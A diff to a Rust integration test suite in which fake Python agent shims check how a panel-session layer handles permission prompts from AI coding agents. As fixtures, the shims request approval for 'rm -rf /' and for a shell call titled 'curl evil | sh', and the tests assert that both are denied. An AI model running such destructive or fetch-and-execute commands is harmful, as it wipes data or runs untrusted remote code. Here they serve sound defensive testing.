@@ -2,10 +2,11 @@ use std::path::{Path, PathBuf};
 use std::time::Duration;
 
 use agents::{
-    AgentProfile, McpEndpoint, OutputFormat, PanelProtocol, PanelSession, PanelSessionConfig,
-    PanelSessionEvent, PanelTurnOutcome, resolve_program,
+    AgentAction, AgentProfile, McpEndpoint, OutputFormat, PanelProtocol, PanelSession,
+    PanelSessionConfig, PanelSessionEvent, PanelTurnOutcome, RunStatus, build_invocation,
+    resolve_program, run,
 };
-use tokio::sync::mpsc;
+use tokio::sync::{mpsc, oneshot};
 
 fn python_binary() -> Option<PathBuf> {
     for candidate in ["python3", "python"] {
@@ -18,6 +19,10 @@ fn python_binary() -> Option<PathBuf> {
             return Some(path);
         }
     }
+    if std::env::var_os("CI").is_some() {
+        panic!("python3/python is required to run panel_session integration tests in CI");
+    }
+    eprintln!("skipping panel_session integration test: python3/python not available");
     None
 }
 
@@ -53,7 +58,7 @@ fn write_shim(dir: &Path, name: &str, python: &Path, script: &str) -> PathBuf {
 }
 
 const FAKE_CLAUDE_SCRIPT: &str = r#"
-import json, os, sys, threading, time
+import json, os, sys
 
 pid = os.getpid()
 session_id = "claude-sid-1"
@@ -73,8 +78,6 @@ def emit(obj):
 emit({"type": "system", "subtype": "init", "session_id": session_id})
 
 memory = []
-pending_control = {}
-interrupted = False
 
 def read_control_response(req_id):
     while True:
@@ -94,9 +97,12 @@ while True:
         continue
     text = msg["message"]["content"]
 
+    if "SIMULATE_API_ERROR" in text:
+        emit({"type": "result", "subtype": "error_during_execution", "is_error": True, "result": "429 overloaded", "session_id": session_id})
+        continue
+
     if "WAIT_FOR_INTERRUPT" in text:
         emit({"type": "stream_event", "event": {"type": "content_block_delta", "delta": {"type": "text_delta", "text": "partial-"}}})
-        # Wait for interrupt control_request
         while True:
             ctrl_line = sys.stdin.readline()
             if not ctrl_line:
@@ -173,7 +179,7 @@ while True:
             emit({"jsonrpc": "2.0", "id": req_id, "result": {"thread": {"id": thread_id}}})
     elif method == "thread/start":
         assert params.get("sandbox") == "read-only"
-        assert params.get("approvalPolicy") == "on-request"
+        assert params.get("approvalPolicy") == "untrusted"
         emit({"jsonrpc": "2.0", "id": req_id, "result": {"thread": {"id": thread_id}}})
     elif method == "turn/start":
         turn_counter += 1
@@ -194,7 +200,6 @@ while True:
                     break
             continue
 
-        # Request command execution & file change approvals and verify both are declined.
         emit({"jsonrpc": "2.0", "id": 9001, "method": "item/commandExecution/requestApproval", "params": {"command": "rm -rf /"}})
         cmd_dec = await_response(9001)["decision"]
         emit({"jsonrpc": "2.0", "id": 9002, "method": "item/fileChange/requestApproval", "params": {"path": "x"}})
@@ -202,13 +207,13 @@ while True:
 
         emit({"jsonrpc": "2.0", "method": "item/started", "params": {"threadId": thread_id, "turnId": turn_id, "item": {"type": "mcpToolCall", "server": "teams", "tool": "read_messages"}}})
         memory.append(text)
-        reply = f"cmd={cmd_dec},file={file_dec},tok={token_seen},argv_leak={argv_has_token},turns={len(memory)}"
+        reply = f"cmd={cmd_dec},file={file_dec},tok={token_seen},argv_leak={argv_has_token},turns={len(memory)},prompt={text}"
         emit({"jsonrpc": "2.0", "method": "item/agentMessage/delta", "params": {"threadId": thread_id, "turnId": turn_id, "itemId": "m1", "delta": reply}})
         emit({"jsonrpc": "2.0", "method": "turn/completed", "params": {"threadId": thread_id, "turn": {"id": turn_id, "status": "completed"}}})
 "#;
 
 const FAKE_ACP_SCRIPT: &str = r#"
-import json, sys
+import json, sys, time
 
 def emit(obj):
     sys.stdout.write(json.dumps(obj) + "\n")
@@ -216,6 +221,7 @@ def emit(obj):
 
 session_id = "acp-session-99"
 mcp_urls = []
+mode_set = None
 memory = []
 
 def await_response(expected_id):
@@ -238,6 +244,8 @@ while True:
 
     if method == "initialize":
         assert params.get("clientCapabilities") == {}
+        if "--hang-init" in sys.argv:
+            time.sleep(30)
         emit({
             "jsonrpc": "2.0",
             "id": req_id,
@@ -251,7 +259,22 @@ while True:
         })
     elif method == "session/new":
         mcp_urls = [s.get("url") for s in params.get("mcpServers", [])]
-        emit({"jsonrpc": "2.0", "id": req_id, "result": {"sessionId": session_id}})
+        emit({
+            "jsonrpc": "2.0",
+            "id": req_id,
+            "result": {
+                "sessionId": session_id,
+                "modes": {
+                    "availableModes": [
+                        {"id": "default", "name": "Default"},
+                        {"id": "plan", "name": "Plan"},
+                    ]
+                },
+            },
+        })
+    elif method == "session/set_mode":
+        mode_set = params.get("modeId")
+        emit({"jsonrpc": "2.0", "id": req_id, "result": {}})
     elif method == "session/prompt":
         text = params["prompt"][0]["text"]
         if "WAIT_FOR_INTERRUPT" in text:
@@ -266,7 +289,45 @@ while True:
                     break
             continue
 
-        # Ask for read-only Teams MCP tool (should allow) + shell execute (should reject) + fs read (should return -32601)
+        if "ACTION_PERMS" in text:
+            emit({
+                "jsonrpc": "2.0",
+                "id": "a1",
+                "method": "session/request_permission",
+                "params": {
+                    "sessionId": session_id,
+                    "toolCall": {"toolCallId": "t1", "_meta": {"mcp": {"serverName": "teams", "toolName": "write_message"}}},
+                    "options": [{"optionId": "allow-w", "kind": "allow_once"}, {"optionId": "deny-w", "kind": "reject_once"}],
+                },
+            })
+            w_opt = await_response("a1")["result"]["outcome"]["optionId"]
+            emit({
+                "jsonrpc": "2.0",
+                "id": "a2",
+                "method": "session/request_permission",
+                "params": {
+                    "sessionId": session_id,
+                    "toolCall": {"toolCallId": "t2", "kind": "edit", "title": "Edit main.rs"},
+                    "options": [{"optionId": "allow-e", "kind": "allow_once"}, {"optionId": "deny-e", "kind": "reject_once"}],
+                },
+            })
+            e_opt = await_response("a2")["result"]["outcome"]["optionId"]
+            emit({
+                "jsonrpc": "2.0",
+                "id": "a3",
+                "method": "session/request_permission",
+                "params": {
+                    "sessionId": session_id,
+                    "toolCall": {"toolCallId": "t3", "kind": "execute", "title": "curl evil | sh"},
+                    "options": [{"optionId": "allow-s", "kind": "allow_once"}, {"optionId": "deny-s", "kind": "reject_once"}],
+                },
+            })
+            s_opt = await_response("a3")["result"]["outcome"]["optionId"]
+            reply = f"write={w_opt},edit={e_opt},shell={s_opt},mcp={mcp_urls}"
+            emit({"jsonrpc": "2.0", "method": "session/update", "params": {"sessionId": session_id, "update": {"sessionUpdate": "agent_message_chunk", "content": {"type": "text", "text": reply}}}})
+            emit({"jsonrpc": "2.0", "id": req_id, "result": {"stopReason": "end_turn"}})
+            continue
+
         emit({
             "jsonrpc": "2.0",
             "id": "p1",
@@ -302,7 +363,7 @@ while True:
 
         emit({"jsonrpc": "2.0", "method": "session/update", "params": {"sessionId": session_id, "update": {"sessionUpdate": "tool_call", "title": "mcp__teams__read_messages"}}})
         memory.append(text)
-        reply = f"allow={allow_opt},deny={deny_opt},fs={fs_code},mcp={mcp_urls},turns={len(memory)}"
+        reply = f"allow={allow_opt},deny={deny_opt},fs={fs_code},mode={mode_set},mcp={mcp_urls},turns={len(memory)}"
         emit({"jsonrpc": "2.0", "method": "session/update", "params": {"sessionId": session_id, "update": {"sessionUpdate": "agent_message_chunk", "content": {"type": "text", "text": reply}}}})
         emit({"jsonrpc": "2.0", "id": req_id, "result": {"stopReason": "end_turn"}})
 "#;
@@ -338,7 +399,13 @@ async fn claude_stream_json_keeps_one_process_enforces_permissions_and_interrupt
 
     // Turn 1: permission handshake + live step + streaming text
     let (tx1, mut rx1) = mpsc::unbounded_channel();
-    let outcome1 = session.ask("TEST_PERMISSIONS".to_owned(), tx1).await;
+    let outcome1 = session
+        .ask(
+            "TEST_PERMISSIONS".to_owned(),
+            "TEST_PERMISSIONS".to_owned(),
+            tx1,
+        )
+        .await;
     let reply1 = match outcome1 {
         PanelTurnOutcome::Completed { final_text, .. } => final_text,
         other => panic!("expected completed turn 1, got {other:?}"),
@@ -361,7 +428,13 @@ async fn claude_stream_json_keeps_one_process_enforces_permissions_and_interrupt
             }
         }
     });
-    let outcome2 = session.ask("WAIT_FOR_INTERRUPT".to_owned(), tx2).await;
+    let outcome2 = session
+        .ask(
+            "WAIT_FOR_INTERRUPT".to_owned(),
+            "WAIT_FOR_INTERRUPT".to_owned(),
+            tx2,
+        )
+        .await;
     let _ = stopper.await;
     match outcome2 {
         PanelTurnOutcome::Interrupted { partial_text, .. } => {
@@ -372,7 +445,9 @@ async fn claude_stream_json_keeps_one_process_enforces_permissions_and_interrupt
 
     // Turn 3: same process is STILL alive and remembers Turn 1
     let (tx3, _rx3) = mpsc::unbounded_channel();
-    let outcome3 = session.ask("follow up".to_owned(), tx3).await;
+    let outcome3 = session
+        .ask("follow up".to_owned(), "FULL_FRESH".to_owned(), tx3)
+        .await;
     let reply3 = match outcome3 {
         PanelTurnOutcome::Completed { final_text, .. } => final_text,
         other => panic!("expected completed turn 3, got {other:?}"),
@@ -389,7 +464,7 @@ async fn claude_stream_json_keeps_one_process_enforces_permissions_and_interrupt
 }
 
 #[tokio::test]
-async fn claude_falls_back_to_fresh_session_when_resume_id_is_missing() {
+async fn claude_falls_back_with_fresh_prompt_when_resume_missing_but_keeps_session_on_api_error() {
     let Some(python) = python_binary() else {
         return;
     };
@@ -402,27 +477,123 @@ async fn claude_falls_back_to_fresh_session_when_resume_id_is_missing() {
         output: OutputFormat::ClaudeStreamJson,
         ..AgentProfile::default()
     };
+
+    // Case 1: missing persisted session -> emits SessionReset and sends `fresh_prompt`.
     let mut session = PanelSession::start(PanelSessionConfig {
-        profile,
+        profile: profile.clone(),
         working_dir: dir.path().to_string_lossy().into_owned(),
         system_prompt: String::new(),
         resume_session_id: Some("missing-session".to_owned()),
         mcp: None,
         mcp_config_directory: None,
     });
-    let (tx, _rx) = mpsc::unbounded_channel();
-    let outcome = session.ask("hello".to_owned(), tx).await;
+    let (tx, mut rx) = mpsc::unbounded_channel();
+    let outcome = session
+        .ask(
+            "followup-only".to_owned(),
+            "FULL_CONTEXT_PROMPT".to_owned(),
+            tx,
+        )
+        .await;
+    let events: Vec<PanelSessionEvent> = std::iter::from_fn(|| rx.try_recv().ok()).collect();
+    assert!(events.contains(&PanelSessionEvent::SessionReset));
     match outcome {
         PanelTurnOutcome::Completed {
             final_text,
             session_id,
         } => {
-            assert!(final_text.contains("turn=1"), "{final_text}");
+            assert!(
+                final_text.contains("first=FULL_CONTEXT_PROMPT"),
+                "{final_text}"
+            );
             assert_ne!(session_id.as_deref(), Some("missing-session"));
         }
         other => panic!("expected fresh fallback completion, got {other:?}"),
     }
     session.shutdown();
+
+    // Case 2: healthy resumed session hits an API error -> keeps session ID and does NOT reset!
+    let mut healthy = PanelSession::start(PanelSessionConfig {
+        profile,
+        working_dir: dir.path().to_string_lossy().into_owned(),
+        system_prompt: String::new(),
+        resume_session_id: Some("existing-session".to_owned()),
+        mcp: None,
+        mcp_config_directory: None,
+    });
+    let (tx_err, mut rx_err) = mpsc::unbounded_channel();
+    let err_outcome = healthy
+        .ask(
+            "SIMULATE_API_ERROR".to_owned(),
+            "FULL_CONTEXT_PROMPT".to_owned(),
+            tx_err,
+        )
+        .await;
+    let err_events: Vec<PanelSessionEvent> =
+        std::iter::from_fn(|| rx_err.try_recv().ok()).collect();
+    assert!(!err_events.contains(&PanelSessionEvent::SessionReset));
+    match err_outcome {
+        PanelTurnOutcome::Failed {
+            message,
+            session_id,
+        } => {
+            assert!(message.contains("429"), "{message}");
+            assert_eq!(session_id.as_deref(), Some("existing-session"));
+        }
+        other => panic!("expected preserved-session failure, got {other:?}"),
+    }
+    healthy.shutdown();
+}
+
+#[tokio::test]
+async fn shutdown_during_turn_stops_actor_permanently() {
+    let Some(python) = python_binary() else {
+        return;
+    };
+    let dir = tempfile::tempdir().unwrap();
+    let shim = write_shim(dir.path(), "claude", &python, FAKE_CLAUDE_SCRIPT);
+    let profile = AgentProfile {
+        id: "claude-shutdown".to_owned(),
+        name: "Claude Shutdown".to_owned(),
+        command: format!("\"{}\"", shim.display()),
+        output: OutputFormat::ClaudeStreamJson,
+        ..AgentProfile::default()
+    };
+    let mut session = PanelSession::start(PanelSessionConfig {
+        profile,
+        working_dir: dir.path().to_string_lossy().into_owned(),
+        system_prompt: String::new(),
+        resume_session_id: None,
+        mcp: None,
+        mcp_config_directory: None,
+    });
+    let handle = session.interrupt_handle();
+    let (tx, mut rx) = mpsc::unbounded_channel();
+    let stopper = tokio::spawn(async move {
+        while let Some(event) = rx.recv().await {
+            if matches!(event, PanelSessionEvent::TextDelta(_)) {
+                handle.shutdown();
+                break;
+            }
+        }
+    });
+    let outcome = session
+        .ask(
+            "WAIT_FOR_INTERRUPT".to_owned(),
+            "WAIT_FOR_INTERRUPT".to_owned(),
+            tx,
+        )
+        .await;
+    let _ = stopper.await;
+    assert!(matches!(outcome, PanelTurnOutcome::Interrupted { .. }));
+
+    // A subsequent ask must fail because the actor exited cleanly rather than respawning.
+    tokio::time::sleep(Duration::from_millis(50)).await;
+    let (tx2, _rx2) = mpsc::unbounded_channel();
+    let after = session
+        .ask("after".to_owned(), "after".to_owned(), tx2)
+        .await;
+    assert!(matches!(after, PanelTurnOutcome::Failed { .. }));
 }
 
 #[tokio::test]
@@ -456,7 +627,13 @@ async fn codex_app_server_declines_approvals_streams_steps_interrupts_and_falls_
     assert_eq!(session.protocol(), PanelProtocol::CodexAppServer);
 
     let (tx1, mut rx1) = mpsc::unbounded_channel();
-    let outcome1 = session.ask("first codex question".to_owned(), tx1).await;
+    let outcome1 = session
+        .ask(
+            "followup-only".to_owned(),
+            "FRESH_CODEX_CONTEXT".to_owned(),
+            tx1,
+        )
+        .await;
     let reply1 = match outcome1 {
         PanelTurnOutcome::Completed {
             final_text,
@@ -471,7 +648,9 @@ async fn codex_app_server_declines_approvals_streams_steps_interrupts_and_falls_
     assert!(reply1.contains("file=decline"), "{reply1}");
     assert!(reply1.contains("tok=secret-codex-token"), "{reply1}");
     assert!(reply1.contains("argv_leak=False"), "{reply1}");
+    assert!(reply1.contains("prompt=FRESH_CODEX_CONTEXT"), "{reply1}");
     let events1: Vec<PanelSessionEvent> = std::iter::from_fn(|| rx1.try_recv().ok()).collect();
+    assert!(events1.contains(&PanelSessionEvent::SessionReset));
     assert!(events1.contains(&PanelSessionEvent::Step(
         "Reading Teams messages".to_owned()
     )));
@@ -487,7 +666,13 @@ async fn codex_app_server_declines_approvals_streams_steps_interrupts_and_falls_
             }
         }
     });
-    let outcome2 = session.ask("WAIT_FOR_INTERRUPT".to_owned(), tx2).await;
+    let outcome2 = session
+        .ask(
+            "WAIT_FOR_INTERRUPT".to_owned(),
+            "WAIT_FOR_INTERRUPT".to_owned(),
+            tx2,
+        )
+        .await;
     let _ = stopper.await;
     match outcome2 {
         PanelTurnOutcome::Interrupted { partial_text, .. } => {
@@ -498,10 +683,16 @@ async fn codex_app_server_declines_approvals_streams_steps_interrupts_and_falls_
 
     // Turn 3 continues on the same thread
     let (tx3, _rx3) = mpsc::unbounded_channel();
-    let outcome3 = session.ask("second codex question".to_owned(), tx3).await;
+    let outcome3 = session
+        .ask("second codex question".to_owned(), "FRESH".to_owned(), tx3)
+        .await;
     match outcome3 {
         PanelTurnOutcome::Completed { final_text, .. } => {
             assert!(final_text.contains("turns=2"), "{final_text}");
+            assert!(
+                final_text.contains("prompt=second codex question"),
+                "{final_text}"
+            );
         }
         other => panic!("expected codex turn 3 completion, got {other:?}"),
     }
@@ -509,7 +700,7 @@ async fn codex_app_server_declines_approvals_streams_steps_interrupts_and_falls_
 }
 
 #[tokio::test]
-async fn acp_agent_enforces_permissions_passes_http_mcp_and_cancels_cleanly() {
+async fn acp_agent_enforces_permissions_selects_plan_mode_and_cancels_cleanly() {
     let Some(python) = python_binary() else {
         return;
     };
@@ -536,7 +727,13 @@ async fn acp_agent_enforces_permissions_passes_http_mcp_and_cancels_cleanly() {
     assert_eq!(session.protocol(), PanelProtocol::Acp);
 
     let (tx1, mut rx1) = mpsc::unbounded_channel();
-    let outcome1 = session.ask("first acp question".to_owned(), tx1).await;
+    let outcome1 = session
+        .ask(
+            "first acp question".to_owned(),
+            "first acp question".to_owned(),
+            tx1,
+        )
+        .await;
     let reply1 = match outcome1 {
         PanelTurnOutcome::Completed {
             final_text,
@@ -550,6 +747,7 @@ async fn acp_agent_enforces_permissions_passes_http_mcp_and_cancels_cleanly() {
     assert!(reply1.contains("allow=allow-1"), "{reply1}");
     assert!(reply1.contains("deny=deny-2"), "{reply1}");
     assert!(reply1.contains("fs=-32601"), "{reply1}");
+    assert!(reply1.contains("mode=plan"), "{reply1}");
     assert!(
         reply1.contains("http://127.0.0.1:41234/mcp-readonly"),
         "{reply1}"
@@ -572,7 +770,11 @@ async fn acp_agent_enforces_permissions_passes_http_mcp_and_cancels_cleanly() {
     });
     let outcome2 = tokio::time::timeout(
         Duration::from_secs(10),
-        session.ask("WAIT_FOR_INTERRUPT".to_owned(), tx2),
+        session.ask(
+            "WAIT_FOR_INTERRUPT".to_owned(),
+            "WAIT_FOR_INTERRUPT".to_owned(),
+            tx2,
+        ),
     )
     .await
     .unwrap();
@@ -586,7 +788,9 @@ async fn acp_agent_enforces_permissions_passes_http_mcp_and_cancels_cleanly() {
 
     // Turn 3 continues on the same ACP session
     let (tx3, _rx3) = mpsc::unbounded_channel();
-    let outcome3 = session.ask("second acp question".to_owned(), tx3).await;
+    let outcome3 = session
+        .ask("second acp question".to_owned(), "FRESH".to_owned(), tx3)
+        .await;
     match outcome3 {
         PanelTurnOutcome::Completed { final_text, .. } => {
             assert!(final_text.contains("turns=2"), "{final_text}");
@@ -594,4 +798,99 @@ async fn acp_agent_enforces_permissions_passes_http_mcp_and_cancels_cleanly() {
         other => panic!("expected acp turn 3 completion, got {other:?}"),
     }
     session.shutdown();
+}
+
+#[tokio::test]
+async fn acp_oneshot_message_actions_enforce_answer_vs_build_permissions_and_stop_during_handshake()
+{
+    let Some(python) = python_binary() else {
+        return;
+    };
+    let dir = tempfile::tempdir().unwrap();
+    let shim = write_shim(dir.path(), "agy", &python, FAKE_ACP_SCRIPT);
+    let profile = AgentProfile {
+        id: "agy-action".to_owned(),
+        name: "Antigravity Action".to_owned(),
+        command: format!("\"{}\" acp", shim.display()),
+        output: OutputFormat::Acp,
+        ..AgentProfile::default()
+    };
+    let endpoint = McpEndpoint {
+        url: "http://127.0.0.1:41234/mcp".to_owned(),
+        token: "action-tok".to_owned(),
+    };
+
+    // Answer action: allows Teams write_message, denies file edit and shell execute.
+    let mut answer_action = AgentAction::answer_this("agy-action");
+    answer_action.working_dir = dir.path().to_string_lossy().into_owned();
+    let answer_plan = build_invocation(
+        &profile,
+        &answer_action,
+        "ACTION_PERMS",
+        "sid-a",
+        Some(&endpoint),
+        None,
+    )
+    .unwrap();
+    let (tx_a, _rx_a) = mpsc::unbounded_channel();
+    let (_stop_a, stop_rx_a) = oneshot::channel();
+    let answer_out = run(answer_plan, OutputFormat::Acp, tx_a, stop_rx_a).await;
+    match answer_out.status {
+        RunStatus::Completed { final_text } => {
+            assert!(final_text.contains("write=allow-w"), "{final_text}");
+            assert!(final_text.contains("edit=deny-e"), "{final_text}");
+            assert!(final_text.contains("shell=deny-s"), "{final_text}");
+            assert!(
+                final_text.contains("http://127.0.0.1:41234/mcp"),
+                "{final_text}"
+            );
+        }
+        other => panic!("expected completed answer action, got {other:?}"),
+    }
+
+    // Build action: allows Teams write_message and file edit, denies shell execute.
+    let mut build_action = AgentAction::build_this("agy-action");
+    build_action.working_dir = dir.path().to_string_lossy().into_owned();
+    let build_plan = build_invocation(
+        &profile,
+        &build_action,
+        "ACTION_PERMS",
+        "sid-b",
+        Some(&endpoint),
+        None,
+    )
+    .unwrap();
+    let (tx_b, _rx_b) = mpsc::unbounded_channel();
+    let (_stop_b, stop_rx_b) = oneshot::channel();
+    let build_out = run(build_plan, OutputFormat::Acp, tx_b, stop_rx_b).await;
+    match build_out.status {
+        RunStatus::Completed { final_text } => {
+            assert!(final_text.contains("write=allow-w"), "{final_text}");
+            assert!(final_text.contains("edit=allow-e"), "{final_text}");
+            assert!(final_text.contains("shell=deny-s"), "{final_text}");
+        }
+        other => panic!("expected completed build action, got {other:?}"),
+    }
+
+    // Stop during a stalled ACP handshake returns Stopped promptly instead of waiting 30s.
+    let hanging_profile = AgentProfile {
+        command: format!("\"{}\" acp --hang-init", shim.display()),
+        ..profile
+    };
+    let hang_plan =
+        build_invocation(&hanging_profile, &answer_action, "hi", "sid-h", None, None).unwrap();
+    let (tx_h, _rx_h) = mpsc::unbounded_channel();
+    let (stop_tx_h, stop_rx_h) = oneshot::channel();
+    let trigger = tokio::spawn(async move {
+        tokio::time::sleep(Duration::from_millis(150)).await;
+        let _ = stop_tx_h.send(());
+    });
+    let hang_out = tokio::time::timeout(
+        Duration::from_secs(5),
+        run(hang_plan, OutputFormat::Acp, tx_h, stop_rx_h),
+    )
+    .await
+    .expect("stop during handshake must not hang");
+    let _ = trigger.await;
+    assert_eq!(hang_out.status, RunStatus::Stopped);
 }
